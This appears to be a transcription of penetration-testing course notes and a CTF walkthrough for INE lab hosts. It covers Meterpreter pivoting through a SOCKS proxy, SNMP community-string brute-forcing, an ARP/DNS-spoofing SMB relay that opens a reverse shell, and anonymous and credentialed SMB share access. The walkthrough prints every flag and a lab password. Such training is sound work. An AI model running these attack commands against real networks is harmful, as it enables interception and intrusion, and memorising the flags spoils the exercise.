+/etc/proxychains4.conf):
+
+Command:
+cat /etc/proxychains4.conf
+
+================================================================================
+PAGE 17
+================================================================================
+
+[1]
+# (auth types supported: "basic"-http  "user/pass"-socks)
+#
+[ProxyList]
+# add proxy here ...
+# meanwile
+# defaults set to "tor"
+socks4  127.0.0.1 9050
+
+We can notice, socks4 port is 9050.
+
+Now, let's run the Metasploit socks proxy auxiliary server module on port 9050.
+
+Commands:
+background
+use auxiliary/server/socks_proxy
+show options
+
+meterpreter > background
+[*] Backgrounding session 1...
+msf6 exploit(windows/smb/psexec) > use auxiliary/server/socks_proxy
+msf6 auxiliary(server/socks_proxy) > show options
+
+Module options (auxiliary/server/socks_proxy):
+
+   Name      Current Setting  Required  Description
+   ----      ---------------  --------  -----------
+   SRVHOST   0.0.0.0          yes       The local host or network interface to listen on. This
+                                       must be an address on the local machine or 0.0.0.0 to
+                                       listen on all addresses.
+   SRVPORT   1080             yes       The port to listen on
+   VERSION   5                yes       The SOCKS version to use (Accepted: 4a, 5)
+
+
+When VERSION is 5:
+
+   Name      Current Setting  Required  Description
+   ----      ---------------  --------  -----------
+   PASSWORD                   no        Proxy password for SOCKS5 listener
+   USERNAME                   no        Proxy username for SOCKS5 listener
+
+
+Auxiliary action:
+
+   Name     Description
+   ----     -----------
+   Proxy    Run a SOCKS proxy server
+
+
+View the full module info with the info, or info -d command.
+
+msf6 auxiliary(server/socks_proxy) >
+
+We notice that SRVPORT is 1080, and VERSION is 5 mentioned in the module options. But, we need to
+set the port to 9050 and the version to 4a. Let's change both the values then run the server.
+================================================================================
+PAGE 18
+================================================================================
+
+[1]
+set SRVPORT 9050
+set VERSION 4a
+exploit
+jobs
+
+msf6 auxiliary(server/socks_proxy) > set SRVPORT 9050
+SRVPORT => 9050
+msf6 auxiliary(server/socks_proxy) > set VERSION 4a
+VERSION => 4a
+msf6 auxiliary(server/socks_proxy) > exploit
+[*] Auxiliary module running as background job 0.
+[*] Starting the SOCKS proxy server
+msf6 auxiliary(server/socks_proxy) > jobs
+
+Jobs
+====
+
+  Id  Name
+  --  ----
+  0   Auxiliary: server/socks_proxy
+
+msf6 auxiliary(server/socks_proxy) >
+
+We can notice that the server is running perfectly.
+
+Step 16: Now, let's run nmap with proxychains to identify SMB port (445) on the pivot machine, i.e.
+demo1.ine.local
+
+We could also specify multiple ports. But, in this case, we are only interested in SMB service.
+
+Command:
+proxychains nmap demo1.ine.local -sT -Pn -sV -p 445
+
+================================================================================
+PAGE 19
+================================================================================
+
+[1]
+We notice that port 445 is open on the target machine.
+
+Step 17: Now, let's use the net view command to find all resources shared by the demo1.ine.local
+machine.
+
+Interact with the meterpreter session again.
+
+Commands:
+sessions -i 1
+shell
+net view 10.0.28.125
+
+msf6 auxiliary(server/socks_proxy) > sessions -i 1
+[*] Starting interaction with 1...
+
+meterpreter > shell
+Process 1272 created.
+Channel 7 created.
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>net view 10.0.28.125
+net view 10.0.28.125
+System error 5 has occurred.
+
+Access is denied.
+
+C:\Windows\system32>
+
+We have received the Access is denied. message.
+
+Well, currently, we are running as NT AUTHORITY\SYSTEM privilege. Let's migrate the process into
+explorer.exe and reaccess it.
+
+================================================================================
+PAGE 20
+================================================================================
+
+[1]
+CTRL + C
+migrate -N explorer.exe
+shell
+net view 10.0.28.125
+
+C:\Windows\system32>^C
+Terminate channel 7? [y/N] y
+meterpreter > migrate -N explorer.exe
+[*] Migrating from 888 to 2764...
+[*] Migration completed successfully.
+meterpreter > shell
+Process 2260 created.
+Channel 1 created.
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>net view 10.0.28.125
+net view 10.0.28.125
+Shared resources at 10.0.28.125
+
+
+Share name  Type  Used as  Comment
+
+-------------------------------------------------------------------------------
+Documents   Disk
+K           Disk
+The command completed successfully.
+
+C:\Windows\system32>
+
+This time we can see two shared resources. Documents and K drive. And, this confirms that pivot target
+(demo1.ine.local) allows Null Sessions, so we can access the shared resources. Also, we can achieve the
+same goal in several ways.
+
+Step 18: Now, we can map the shared drive to the demo.ine.local machine using the 'net' command.
+Let's map the shared resources, i.e., the Documents and K drive.
+
+Commands:
+net use D: \\10.0.28.125\Documents
+net use K: \\10.0.28.125\K$
+
+================================================================================
+PAGE 21
+================================================================================
+
+[1]
+C:\Windows\system32>net use D: \\10.0.28.125\Documents
+net use D: \\10.0.28.125\Documents
+The command completed successfully.
+
+C:\Windows\system32>net use K: \\10.0.28.125\K$
+net use K: \\10.0.28.125\K$
+The command completed successfully.
+
+C:\Windows\system32>
+
+We successfully mapped the resources to D and K drives.
+
+Step 19: Let's check what is inside these mapped drives.
+
+Commands:
+dir D:
+dir K:
+
+C:\Windows\system32>dir D:
+dir D:
+ Volume in drive D has no label.
+ Volume Serial Number is 5CD6-020B
+
+ Directory of D:\
+
+01/04/2022  05:22 AM    <DIR>          .
+01/04/2022  05:22 AM    <DIR>          ..
+01/04/2022  05:07 AM             1,425 Confidential.txt
+01/04/2022  05:22 AM                70 FLAG2.txt
+               2 File(s)          1,495 bytes
+               2 Dir(s)   6,608,797,696 bytes free
+================================================================================
+PAGE 22
+================================================================================
+
+[1]
+Simple Network Management Protocol (SNMP)
+
+• SNMP is an application layer protocol that typically uses UDP for transport. It
+  involves three primary components:
+  + SNMP Manager: The system responsible for querying and interacting with SNMP agents on
+    networked devices.
+  + SNMP Agent: Software running on networked devices that responds to SNMP queries and
+    sends traps.
+  + Management Information Base (MIB): A hierarchical database that defines the structure of
+    data available through SNMP. Each piece of data has a unique Object Identifier (OID)
+
+[2]
+Simple Network Management Protocol (SNMP)
+
+• Versions of SNMP:
+  + SNMPv1: The earliest version, using community strings (essentially passwords) for
+    authentication.
+  + SNMPv2c: An improved version with support for bulk transfers but still relying on
+    community strings for authentication.
+  + SNMPv3: Introduced security features, including encryption, message integrity, and
+    user-based authentication
+• Ports:
+  + Port 161 (UDP): Used for SNMP queries.
+  + Port 162 (UDP): Used for SNMP traps (notifications)
+
+================================================================================
+PAGE 23
+================================================================================
+
+[1]
+SNMP Enumeration
+
+• SNMP enumeration in penetration testing involves querying SNMP-enabled devices to gather
+  information useful for identifying potential vulnerabilities, misconfigurations, or points
+  of attack.
+• Here are the key objectives and outcomes of SNMP enumeration during a pentest:
+
+[2]
+SNMP Enumeration
+
+• Identify SNMP-Enabled Devices: Determine which devices on the network have SNMP enabled and
+  whether they are vulnerable to information leakage or attacks.
+• Extract System Information: Collect system-related data like device names, operating
+  systems, software versions, network interfaces, and more.
+• Identify SNMP Community Strings: Test for default or weak community strings, which can
+  grant unauthorized access to device information.
+• Retrieve Network Configurations: Gather information about routing tables, network
+  interfaces, IP addresses, and other network-specific details.
+• Collect User and Group Information: In some cases, SNMP can reveal user account information
+  and access permissions.
+• Identify Services and Applications: Find out which services and applications are running on
+  the target devices, potentially leading to further attack vectors.
+
+================================================================================
+PAGE 24
+================================================================================
+
+[1]
+root@INE:~# nmap -sU -p 161 demo.ine.local
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 22:25 IST
+Nmap scan report for demo.ine.local (10.4.25.28)
+Host is up (0.011s latency).
+PORT      STATE SERVICE
+161/udp   open  snmp
+
+Nmap done: 1 IP address (1 host up) scanned in 0.31 seconds
+root@INE:~# ls -al /usr/share/nmap/scripts/ | grep -e "snmp"
+-rw-r--r-- 1 root root  7816 Oct 26  2021 snmp-brute.nse
+-rw-r--r-- 1 root root  4388 Oct 26  2021 snmp-hh3c-logins.nse
+-rw-r--r-- 1 root root  5216 Oct 26  2021 snmp-info.nse
+-rw-r--r-- 1 root root 28644 Oct 26  2021 snmp-interfaces.nse
+-rw-r--r-- 1 root root  5978 Oct 26  2021 snmp-ios-config.nse
+-rw-r--r-- 1 root root  4156 Oct 26  2021 snmp-netstat.nse
+-rw-r--r-- 1 root root  4431 Oct 26  2021 snmp-processes.nse
+-rw-r--r-- 1 root root  1857 Oct 26  2021 snmp-sysdescr.nse
+-rw-r--r-- 1 root root  2570 Oct 26  2021 snmp-win32-services.nse
+-rw-r--r-- 1 root root  2739 Oct 26  2021 snmp-win32-shares.nse
+-rw-r--r-- 1 root root  4713 Oct 26  2021 snmp-win32-software.nse
+-rw-r--r-- 1 root root  2016 Oct 26  2021 snmp-win32-users.nse
+
+[2]
+root@INE:~# nmap -sU -p 161 --script=snmp-brute demo.ine.local
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 22:28 IST
+Nmap scan report for demo.ine.local (10.4.25.28)
+Host is up (0.0089s latency).
+PORT      STATE SERVICE
+161/udp   open  snmp
+| snmp-brute:
+|   public - Valid credentials
+|   private - Valid credentials
+|_  secret - Valid credentials
+
+Nmap done: 1 IP address (1 host up) scanned in 1.88 seconds
+
+[3]
+PORT      STATE SERVICE  VERSION
+161/udp   open  snmp     SNMPv1 server (public)
+Service Info: Host: AttackDefense
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 7.61 seconds
+root@INE:~# snmpwalk -v 1 -c public demo.ine.loc
+
+================================================================================
+PAGE 25
+================================================================================
+
+[1]
+root@INE:~# nmap -sU -p 161 --script snmp-* demo.ine.local > snmpinfo
+
+[2]
+[the top of the scan output is scrolled off the window; the visible lines follow]
+
+|   Status: up
+|   Traffic stats: 369.59 Kb sent, 384.82 Kb received
+|   AWS PV Network Device #0-QoS Packet Scheduler-0000\x00
+|     MAC address: 0e:3e:da:38:42:d5 (Unknown)
+|     Type: ethernetCsmacd Speed: 1 Gbps
+|     Status: up
+|     Traffic stats: 369.59 Kb sent, 384.82 Kb received
+|   AWS PV Network Device #0-WFP 802.3 MAC Layer LightWeight Filter-0000\x00
+|     MAC address: 0e:3e:da:38:42:d5 (Unknown)
+|     Type: ethernetCsmacd Speed: 1 Gbps
+|     Status: up
+|     Traffic stats: 369.59 Kb sent, 384.82 Kb received
+| snmp-win32-users:
+|   Administrator
+|   DefaultAccount
+|   Guest
+|   WDAGUtilityAccount
+|   admin
+| snmp-sysdescr: Hardware: Intel64 Family 6 Model 79 Stepping 1 AT/AT COMPATIBLE - Software: W
+indows Version 6.3 (Build 17763 Multiprocessor Free)
+|_  System uptime: 8m52.49s (53249 timeticks)
+
+Nmap done: 1 IP address (1 host up) scanned in 17.67 seconds
+
+[3]
+root@INE:~# snmpwalk -v 1 -c public demo.ine.local
+-v : Specifies SNMP version to use
+-c : Set the community string
+
+[screenshot ends here]
+================================================================================
+PAGE 26
+================================================================================
+
+[1]
+SMB Relay Attack
+
+• An SMB relay attack is a type of network attack where an attacker intercepts SMB
+  (Server Message Block) traffic, manipulates it, and relays it to a legitimate server to
+  gain unauthorized access to resources or perform malicious actions.
+• This type of attack is common in Windows networks, where SMB is used for file sharing,
+  printer sharing, and other network services.
+
+[2]
+How SMB Relay Attacks Work
+
+• Interception: The attacker sets up a man-in-the-middle position between the client and the
+  server. This can be done using various techniques, such as ARP spoofing, DNS poisoning, or
+  setting up a rogue SMB server.
+• Capturing Authentication: When a client connects to a legitimate server via SMB, it sends
+  authentication data. The attacker captures this data, which might include NTLM (NT LAN
+  Manager) hashes.
+• Relaying to a Legitimate Server: Instead of decrypting the captured NTLM hash, the attacker
+  relays it to another server that trusts the source. This allows the attacker to impersonate
+  the user whose hash was captured.
+• Gain Access: If the relay is successful, the attacker can gain access to the resources on
+  the server, which might include sensitive files, databases, or administrative privileges.
+  This access could lead to further lateral movement within the network, compromising
+  additional systems.
+
+================================================================================
+PAGE 27
+================================================================================
+
+[1]
+   Name      Current Setting  Required  Description
+   ----      ---------------  --------  -----------
+   EXITFUNC  thread           yes       Exit technique (Accepted: '', seh, thread, process, none)
+   LHOST     192.168.0.3      yes       The listen address (an interface may be specified)
+   LPORT     4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Automatic
+
+
+msf6 exploit(windows/smb/smb_relay) > set SRVHOST 172.16.5.101
+SRVHOST => 172.16.5.101
+msf6 exploit(windows/smb/smb_relay) > set LHOST 172.16.5.101
+LHOST => 172.16.5.101
+msf6 exploit(windows/smb/smb_relay) > set SMBHOST 172.16.5.10
+SMBHOST => 172.16.5.10
+msf6 exploit(windows/smb/smb_relay) >
+
+[2]
+Network diagram (layout as drawn):
+
+                                  Client                          Default Gateway
+                       fileserver.sportsfoo.com                       172.16.5.1
+                    172.16.5.5          172.16.5.30
+
+        Network: 172.16.5.0/24                            Network: 10.10.10.0/24
+
+  Attacker Machine       Target Machine                 ftp.sportsfoo.com   intranet.sportsfoo.com
+    172.16.5.101      controller.sportsfoo.com               10.10.10.6           10.10.10.10
+                           172.16.5.10
+================================================================================
+PAGE 28
+================================================================================
+
+[1]
+echo "172.16.5.101 *.sportsfoo.com" > dns
+dnsspoof -i eth1 -f dns
+dnsspoof: listening on eth1 [udp dst port 53 and not src 172.16.5.101]
+
+[2]
+echo 1 > /proc/sys/net/ipv4/ip_forward
+arpspoof -i eth1 -t 172.16.5.5 172.16.5.1
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.1 is-at 8:0:27:d4:ee:5d
+
+[3]
+arpspoof -i eth1 -t 172.16.5.1 172.16.5.5
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.5 is-at 8:0:27:d4:ee:5d
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.5 is-at 8:0:27:d4:ee:5d
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.5 is-at 8:0:27:d4:ee:5d
+
+[4]
+msf6 exploit(windows/smb/smb_relay) > exploit
+
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+[*] Started reverse TCP handler on 172.16.5.101:4444
+[*] Started service listener on 172.16.5.101:445
+[*] Server started.
+
+msf6 exploit(windows/smb/smb_relay) > jobs
+
+Jobs
+====
+
+  Id  Name                            Payload                          Payload opts
+  --  ----                            -------                          ------------
+  0   Exploit: windows/smb/smb_relay  windows/meterpreter/reverse_tcp  tcp://172.16.5.101:4444
+
+msf6 exploit(windows/smb/smb_relay) >
+
+[5]
+  Id  Name         Type         Information                       Connection
+  --  ----         ----         -----------                       ----------
+  1   meterpreter  x86/windows  NT AUTHORITY\SYSTEM @ FILESERVER  172.16.5.101:4444 -> 172.16.5.10:49158 (172.16.5.10)
+
+msf6 exploit(windows/smb/smb_relay) >
+
+[*] Sending NTLMSSP NEGOTIATE to 172.16.5.10
+[*] Extracting NTLMSSP CHALLENGE from 172.16.5.10
+[*] Forwarding the NTLMSSP CHALLENGE to 172.16.5.5:49164
+[*] Extracting the NTLMSSP AUTH resolution from 172.16.5.5:49164, and sending Logon Failure response
+[*] Forwarding the NTLMSSP AUTH resolution to 172.16.5.10
+[+] SMB auth relay against 172.16.5.10 succeeded
+[*] Ignoring request from 172.16.5.10, attack already in progress.
+msf6 exploit(windows/smb/smb_relay) > sessions 1
+[*] Starting interaction with 1...
+
+================================================================================
+PAGE 29
+================================================================================
+
+[1]
+Step 2: Configure dnsspoof in order to redirect the victim to our Metasploit system every time there's
+an SMB connection to any host in the domain: sportsfoo.com. Create a file with fake dns entry with all
+subdomains of sportsfoo.com pointing to our attacker machine. Command:
+
+echo "172.16.5.101 *.sportsfoo.com" > dns
+
+We are ready to run dnsspoof: Command:
+
+dnsspoof -i eth1 -f dns
+dnsspoof: listening on eth1 [udp dst port 53 and not src 172.16.5.101]
+
+Step 3: Activate the MiTM attack using the ARP Spoofing technique. Our goal is to poison the traffic
+between our victim, Windows 7 at 172.16.5.5, and the default gateway at 172.16.5.1. In this way, we
+can manipulate the traffic using dnsspoof, which is already running. In order to perform an ARP
+Spoofing attack, we need to enable the IP forwarding as follow: Command:
+
+echo 1 > /proc/sys/net/ipv4/ip_forward
+
+In two separate terminals, start the ARP Spoof attack against 172.16.5.5 and 172.16.5.1 using these
+commands: Commands:
+
+arpspoof -i eth1 -t 172.16.5.5 172.16.5.1
+arpspoof -i eth1 -t 172.16.5.1 172.16.5.5
+
+arpspoof -i eth1 -t 172.16.5.5 172.16.5.1
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.1 is-at 8:0:27:d4:ee:5d
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.1 is-at 8:0:27:d4:ee:5d
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.1 is-at 8:0:27:d4:ee:5d
+
+Note: For further details, the ARP poisoning attack is covered in Poisoning & Sniffing (Lab10). So, every
+time the victim (Windows 7) starts an SMB connection, dnsspoof aligned with the ARP Spoof attack,
+forges the DNS replies telling that the searched DNS address is hosted at the attacker machine:
+
+arpspoof -i eth1 -t 172.16.5.1 172.16.5.5
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.5 is-at 8:0:27:d4:ee:5d
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.5 is-at 8:0:27:d4:ee:5d
+8:0:27:d4:ee:5d 8:0:27:8f:79:cc 0806 42: arp reply 172.16.5.5 is-at 8:0:27:d4:ee:5d
+
+[screenshot ends here]
+================================================================================
+PAGE 30
+================================================================================
+
+[1]
+INE Network Based Attacks CTF 1
+
+Task 1: Get the perimeter host to release its diagnostic token
+An ordinary scan of the perimeter host reveals little of use. A diagnostic service is listening, but
+it only responds to connections that present themselves as low-numbered, well-known traffic (like DNS)
+rather than a random high-numbered source port, anything else is turned away. Work out what source port
+the service expects your connection to come from, present your connection accordingly, and read the
+token it returns.
+
+Task 2: Interrogate the host's management layer
+The perimeter host is monitored. Its management layer will answer questions once you address it
+correctly - but it will not respond to the obvious defaults. Recover the value it expects, then pull
+everything the management layer is willing to disclose. One of those disclosures is a token; another is
+the name of an account you will want later.
+
+Task 3: Enumerate the host's file services without credentials
+The perimeter host shares files. Some of what it shares is available to anyone who asks, with no
+authentication at all. Enumerate the file services, identify which of them will talk to an
+unauthenticated client, and read what was left in the open.
+
+Task 4: Authenticate to the restricted share
+Not everything on the host is public. One share is reserved for a specific account. Between what the
+management layer told you and what the file services confirm, you know who that account is - now find a
+way to authenticate as them and read the restricted material. It also tells you where to go next.
+
+[2]
+Task 5: Reach the internal file server
+There is a second server that you cannot reach from where you are standing. However, the internal server
+trusts your foothold on the perimeter host. Use that foothold to route into the internal server,
+enumerate what it offers, and read the token held on the share that needs no credentials. Adding to the
+complexity, the file server may not be accessible by its hostname, you may need to find its IP on the
+network.
+
+Task 6: Break into the restricted database share
+The internal server keeps its database exports behind a credentialed share. The credentials for it are
+closer than you think - you passed them on the way in. Authenticate to the restricted share and recover
+the final token.
+
+================================================================================
+PAGE 31
+================================================================================
+
+[1]
+root@INE:~# nmap -A -Pn -p- target1.ine.local
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-11-17 19:47 IST
+Nmap scan report for target1.ine.local (192.206.245.3)
+Host is up (0.000053s latency).
+Not shown: 65530 closed tcp ports (reset)
+PORT      STATE SERVICE     VERSION
+22/tcp    open  ssh         OpenSSH 9.6p1 Ubuntu 3ubuntu13.18 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 eb:f9:de:82:70:06:35:cc:d3:b5:6e:23:39:8c:60:f8 (ECDSA)
+|_  256 [ED25519 fingerprint not legible in the capture]
+139/tcp   open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: ASHCROFT)
+199/tcp   open  smux        Linux SNMP multiplexer
+445/tcp   open  netbios-ssn Samba smbd 4.19.5-Ubuntu (workgroup: ASHCROFT)
+13337/tcp open  unknown
+| fingerprint-strings:
+|   DNSStatusRequestTCP, DNSVersionBindReqTCP, FourOhFourRequest, GenericLines, GetRequest,
+|   HTTPOptions, Help, Kerberos, LPDString, NULL, RPCCheck, RTSPRequest, SMBProgNeg,
+|   SSLSessionReq, TLSSessionReq, TerminalServerCookie, X11Probe:
+|_    NETDIAG: access denied (diagnostic channel expects mgmt source port)
+
+[2]
+sudo nc -p 53 target1.ine.local 13337
+ASHCROFT-LOGISTICS NETDIAG v2.1
+link: UP mtu: 1500 mgmt: SNMP(v1) enabled on this host
+diagnostic token: Flag1_8663feaffe58485e81d8a594588c2584
+
+[3]
+snmpwalk -v1 -c mngt target1.ine.local | grep -i flag2
+
+snmpwalk -v1 -c mngt target1.ine.local | grep -i flag2
+
+snmpwalk -v2c -c mngt target1.ine.local .1.3.6.1.4.1.8072 > snmpwalk_enterprise.txt
+grep flag2 snmpwalk_enterprise.txt
+iso.3.6.1.4.1.8072.1.3.2.2.1.3.4.100.105.97.103 = STRING: "/etc/snmp/...
+
+cd /etc/snmp/
+ls -la
+total 24
+drwxr-xr-x 1 root root       4096 Jun 26  2024 .
+drwxr-xr-x 1 root root       4096 Nov 17 18:41 ..
+-rw-r--r-- 1 root root        510 Aug 19  2023 snmp.conf
+-rw-r----- 1 root Debian-snmp 3108 Aug 19  2023 snmpd.conf
+drwxr-xr-x 2 root root       4096 Mar  7  2024 snmpd.conf.d
+
+snmpget -v2c -c mngt target1.ine.local .1.3.6.1.4.1.8072.1.3.2.3.1.2.4.100.105.97.103
+iso.3.6.1.4.1.8072.1.3.2.3.1.2.4.100.105.97.103 = STRING: "Flag2_3e53295bdbba410ea88a8aec504e97af"
+
+================================================================================
+PAGE 32
+================================================================================
+
+[1]
+snmpwalk -v1 -c mngt target1.ine.local .1 > snmp
+
+grep flag2 snmp
+iso.3.6.1.4.1.8072.1.3.2.2.1.3.4.100.105.97.103 = STRING: "/etc/snmp/...
+
+grep account snmp
+iso.3.6.1.4.1.8072.1.3.2.2.1.3.10.98.97.99.107.117.112.110.111.116.101 = STRING: "\"MAINT:
+nightly backup runs as service svc_backup (SMB + SSH on this host). Rotate pw quarterly.\""
+iso.3.6.1.4.1.8072.1.3.2.3.1.1.10.98.97.99.107.117.112.110.111.116.101 = STRING: "MAINT:
+nightly backup runs as service svc_backup (SMB + SSH on this host). Rotate pw quarterly."
+iso.3.6.1.4.1.8072.1.3.2.3.1.2.10.98.97.99.107.117.112.110.111.116.101 = STRING: "MAINT:
+nightly backup runs as service svc_backup (SMB + SSH on this host). Rotate pw quarterly."
+iso.3.6.1.4.1.8072.1.3.2.4.1.2.10.98.97.99.107.117.112.110.111.116.101.1 = STRING: "MAINT:
+nightly backup runs as service svc_backup (SMB + SSH on this host). Rotate pw quarterly."
+
+snmpwalk -v1 -c mngt target1.ine.local 1.3.6.1.4.1.8072.1.3.2.2.1.3.4.100.105.97.103
+iso.3.6.1.4.1.8072.1.3.2.2.1.3.4.100.105.97.103 = STRING: "/etc/snmp/.flag2"
+
+snmpget -v1 -c mngt target1.ine.local 1.3.6.1.4.1.8072.1.3.2.2.1.3.4.100.105.97.103
+iso.3.6.1.4.1.8072.1.3.2.2.1.3.4.100.105.97.103 = STRING: "/etc/snmp/.flag2"
+
+snmpget -v1 -c mngt target1.ine.local .1.3.6.1.4.1.8072.1.3.2.3.1.2.4.100.105.97.103
+iso.3.6.1.4.1.8072.1.3.2.3.1.2.4.100.105.97.103 = STRING: "Flag2_3e53295bdbba410ea88a8aec504e97af"
+
+[2]
+[*] target1.ine.local:445 - Scanned 1 of 1 hosts (100% complete)
+[*] target1.ine.local:445 - Bruteforce completed, 1 credential was successful.
+[*] target1.ine.local:445 - You can open an SMB session with these credentials and CreateSession set
+    to true
+[*] Auxiliary module execution completed
+msf6 auxiliary(scanner/smb/smb_login) >
+
+[3]
+Step by step (no credentials = -n for a null session)
+
+1. List shares anonymously:
+
+   smbclient -L //target1.ine.local -N
+
+2. Try each share anonymously to see which ones allow it:
+
+   smbclient //target1.ine.local/public -N
+   smbclient //target1.ine.local/backup -N
+
+[screenshot ends here]
+================================================================================
+PAGE 33
+================================================================================
+
+[1]
+smbclient //target1.ine.local/public -N
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Tue Nov 17 21:42:29 2026
+  ..                                  D        0  Tue Nov 17 21:42:29 2026
+  notice_to_staff.txt                 N      325  Tue Nov 17 21:42:29 2026
+
+		1981311780 blocks of size 1024. 278110548 blocks available
+smb: \> type notice_to_staff.txt
+type: command not found
+smb: \> get notice_to_staff.txt
+getting file \notice_to_staff.txt of size 325 as notice_to_staff.txt (158.7 KiloBytes/sec) (average 158.7 KiloBytes/sec)
+smb: \> exit
+cat notice_to_staff.txt
+ASHCROFT LOGISTICS - STAFF NOTICE (PUBLIC)
+Reminder: the general 'public' share is world-readable. Do NOT place
+sensitive files here. Backup Operators: use the restricted 'backup'
+share (credentialed access only).
+Perimeter self-check token: Flag3_af431dc2717b448796633718fe6f1c0c
+
+[2]
+smbclient //target1.ine.local/backup -U svc_backup
+Password for [WORKGROUP\svc_backup]:
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Tue Nov 17 21:42:29 2026
+  ..                                  D        0  Tue Nov 17 21:42:29 2026
+  backup_notes.txt                    N      462  Tue Nov 17 21:42:29 2026
+
+		1981311780 blocks of size 1024. 278110264 blocks available
+smb: \> get backup_notes.txt
+getting file \backup_notes.txt of size 462 as backup_notes.txt (451.1 KiloBytes/sec) (average 451.2 KiloBytes/sec)
+smb: \> exit
+cat backup_notes.txt
+ASHCROFT LOGISTICS - BACKUP OPERATIONS (RESTRICTED)
+Backup token: Flag4_574b5cc5911c49fa87125c48827f8a13
+Internal targets reached from this host during nightly jobs:
+FILE@2 target2.ine.local
+Note: FILE@2 only accepts file-share connections originating FROM this host
+(BR-EDGE@1). Direct access from anywhere else is refused. Maintenance is
+performed by hopping through this host (svc_backup has SSH here).
+
+[3]
+svc_backup@target1:~$ ping target2.ine.local
+-bash: ping: command not found
+svc_backup@target1:~$ nmap
+-bash: nmap: command not found
+svc_backup@target1:~$ nslookup target2.ine.local
+-bash: nslookup: command not found
+
+================================================================================
+PAGE 34
+================================================================================
+
+[1]
+svc_backup@target1:/etc$ cat /etc/hosts
+127.0.0.1 localhost
+::1 localhost ip6-localhost ip6-loopback
+fe00::0 ip6-localnet
+ff00::0 ip6-mcastprefix
+ff02::1 ip6-allnodes
+ff02::2 ip6-allrouters
+192.85.138.3 target1.ine.local target1
+192.131.54.2 target1.ine.local target1
+192.85.138.2 INE
+192.85.138.3 target1.ine.local
+svc_backup@target1:/etc$ getent hosts target2.ine.local
+192.131.54.3 target2.ine.local
+svc_backup@target1:/etc$
+
+[2]
+ssh -L 4450:192.131.54.3:445 svc_backup@target1.ine.local
+svc_backup@target1.ine.local's password:
+Welcome to Ubuntu 24.04.4 LTS (GNU/Linux 6.8.0-149-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/pro
+
+This system has been minimized by removing packages and content that are
+not required on a system that users do not log into.
+
+To restore this content, you can run the 'unminimize' command.
+Last login: Tue Nov 17 16:49:18 2026 from 192.85.138.3
+svc_backup@target1:~$ smbclient -L //127.0.0.1 -N -p 4450
+do_connect: Connection to 127.0.0.1 failed (Error NT_STATUS_CONNECTION_REFUSED)
+svc_backup@target1:~$ smbclient -L //192.131.54.3 -N
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	dropbox         Disk      Internal Dropbox
+	sql-backups     Disk      SQL Backups (Restricted)
+	IPC$            IPC       IPC Service (FILE@2 Internal Files)
+SMB1 disabled -- no workgroup available
+svc_backup@target1:~$ smbclient //192.131.54.3/dropbox -N
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Tue Nov 17 16:12:30 2026
+  ..                                  D        0  Tue Nov 17 16:12:30 2026
+  README.txt                          N      330  Tue Nov 17 16:12:30 2026
+
+		1981311780 blocks of size 1024. 278168120 blocks available
+smb: \> get readme.txt
+getting file \readme.txt of size 330 as readme.txt (322.2 KiloBytes/sec) (average 322.3 KiloBytes/sec)
+smb: \> exit
+svc_backup@target1:~$ cat readme.txt
+FILE@2 - DROPBOX (internal, guest-readable)
+Temporary drop location for the internal segment.
+Internal token: Flag5_95e8d92b4d104ed497ff5a04f6c8b4f7
+DB maintenance (do not distribute):
+restricted share : sql-backups
+account : db_admin
+password : Sql! Backup2024
+svc_backup@target1:~$
+
+================================================================================
+PAGE 35
+================================================================================
+
+[1]
+svc_backup@target1:~$ smbclient //192.131.54.3/sql-backups -U db_admin
+Password for [ASHCROFT\db_admin]:
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Tue Nov 17 16:12:30 2026
+  ..                                  D        0  Tue Nov 17 16:12:30 2026
+  db_export.txt                       N      170  Tue Nov 17 16:12:30 2026
+
+		1981311780 blocks of size 1024. 278142976 blocks available
+smb: \> get db_export.txt
+getting file \db_export.txt of size 170 as db_export.txt (166.0 KiloBytes/sec) (average 166.0 KiloBytes/sec)
+smb: \> exit
+svc_backup@target1:~$ cat db_export.txt
+FILE@2 - SQL BACKUPS (RESTRICTED, db_admin only)
+Database export integrity token: Flag6_df50207f0bf8425f8dbbcd03f5fd0c2a
+
+[screenshot ends here]
